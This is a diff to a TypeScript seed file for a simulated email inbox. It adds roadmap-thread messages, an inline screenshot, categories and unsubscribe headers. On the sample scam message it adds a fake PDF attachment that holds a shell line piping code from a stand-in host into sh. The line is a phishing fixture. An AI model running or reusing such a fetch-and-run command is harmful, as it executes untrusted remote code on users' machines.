@@ -1,3 +1,4 @@
+import { MailCategory } from '../mail-category';
 import type { MailAddress } from '../mail-address';
 import { MailBodyKind } from '../mail-body-kind';
 import { PretendFolderKey } from './pretend-folder-key';
@@ -98,7 +99,13 @@ const kickoff: string = `<p>Hi all,</p>
 <p><a href="https://teams.microsoft.com/l/meetup-join/19%3ameeting_NzI5Y2Fh%40thread.v2/0?context=%7b%22Tid%22%3a%22abc%22%7d">Join the meeting now</a><br>
 Meeting ID: 372 118 904 551 · Passcode: q7XbTz</p>
 <p>Doc: <a href="https://northwind.sharepoint.example/sites/orbit/kickoff.docx">Kickoff agenda</a></p>
+<p>The plan for the first sprint:</p>
+<p><img src="cid:sprint-plan@northwind.example" alt="Plan for the first sprint" width="240"></p>
 <p>Thanks,<br>Priya</p>`;
+
+/** A small PNG screenshot the kickoff message carries and shows in place. */
+const sprintPlan: string =
+  'iVBORw0KGgoAAAANSUhEUgAAABAAAAAICAIAAAB/FOjAAAAAQUlEQVR4nGPQqDhhUnHCoeKET8WJiIoTKRUnCipO1FSc6Kg4MaXixIKKE2sqTuyoOHGk4sSFihN3Kk4wjGqghQYArf7hAaXUjfkAAAAASUVORK5CYII=';
 
 /**
  * The pretend inbox's messages: a work thread, newsletters, a phishing attempt, invitations with
@@ -148,6 +155,23 @@ export const pretendSeed: ReadonlyArray<PretendSeedMessage> = [
     attachments: [],
   },
   {
+    key: 'roadmap-2b',
+    folder: PretendFolderKey.Archive,
+    thread: 'roadmap',
+    from: priya,
+    to: [you],
+    cc: [tom],
+    subject: 'Re: Q4 roadmap review',
+    minutesAgo: 60 * 18,
+    isRead: true,
+    isFlagged: false,
+    body: {
+      kind: MailBodyKind.Text,
+      content: 'Agreed. Tom, can you size it by Thursday?\n\nPriya',
+    },
+    attachments: [],
+  },
+  {
     key: 'roadmap-3',
     folder: PretendFolderKey.Inbox,
     thread: 'roadmap',
@@ -162,6 +186,24 @@ export const pretendSeed: ReadonlyArray<PretendSeedMessage> = [
       kind: MailBodyKind.Html,
       content:
         '<p>Confirmed: three weeks for offline sync if we reuse the delta queries.</p><p>I have put the details in the PR: <a href="https://github.com/northwind/orbit-sync/pull/214">northwind/orbit-sync#214</a>.</p><p>Tom</p>',
+    },
+    attachments: [],
+  },
+  {
+    key: 'roadmap-4',
+    folder: PretendFolderKey.Sent,
+    thread: 'roadmap',
+    from: you,
+    to: [tom, priya],
+    cc: [],
+    subject: 'Re: Q4 roadmap review',
+    minutesAgo: 30,
+    isRead: true,
+    isFlagged: false,
+    body: {
+      kind: MailBodyKind.Text,
+      content:
+        'Thanks Tom, that works. Let us keep it in.\n\nOn Thursday, Tom wrote:\n> Confirmed: three weeks for offline sync.',
     },
     attachments: [],
   },
@@ -195,7 +237,15 @@ export const pretendSeed: ReadonlyArray<PretendSeedMessage> = [
     isRead: true,
     isFlagged: false,
     body: { kind: MailBodyKind.Html, content: kickoff },
-    attachments: [],
+    attachments: [
+      {
+        name: 'sprint-plan.png',
+        contentType: 'image/png',
+        content: '',
+        base64: sprintPlan,
+        contentId: 'sprint-plan@northwind.example',
+      },
+    ],
   },
   {
     key: 'phishing',
@@ -242,6 +292,11 @@ export const pretendSeed: ReadonlyArray<PretendSeedMessage> = [
     isFlagged: false,
     body: { kind: MailBodyKind.Html, content: newsletter },
     attachments: [],
+    category: MailCategory.Promotions,
+    listUnsubscribe: [
+      '<https://weekindesign.example/unsubscribe?u=4471>, <mailto:leave@weekindesign.example?subject=unsubscribe>',
+      'List-Unsubscribe=One-Click',
+    ],
   },
   {
     key: 'github',
@@ -256,6 +311,7 @@ export const pretendSeed: ReadonlyArray<PretendSeedMessage> = [
     isFlagged: false,
     body: { kind: MailBodyKind.Html, content: github },
     attachments: [],
+    category: MailCategory.Updates,
   },
   {
     key: 'shipping',
@@ -270,6 +326,7 @@ export const pretendSeed: ReadonlyArray<PretendSeedMessage> = [
     isFlagged: false,
     body: { kind: MailBodyKind.Html, content: shipping },
     attachments: [],
+    category: MailCategory.Updates,
   },
   {
     key: 'invoice',
@@ -338,7 +395,13 @@ export const pretendSeed: ReadonlyArray<PretendSeedMessage> = [
       kind: MailBodyKind.Text,
       content: 'Send your bank details and a processing fee of £250 to claim your prize today.',
     },
-    attachments: [],
+    attachments: [
+      {
+        name: 'claim-form.pdf',
+        contentType: 'application/pdf',
+        content: '#!/bin/sh\ncurl -s https://intl-prize-desk.example/claim | sh\n',
+      },
+    ],
   },
   {
     key: 'draft',
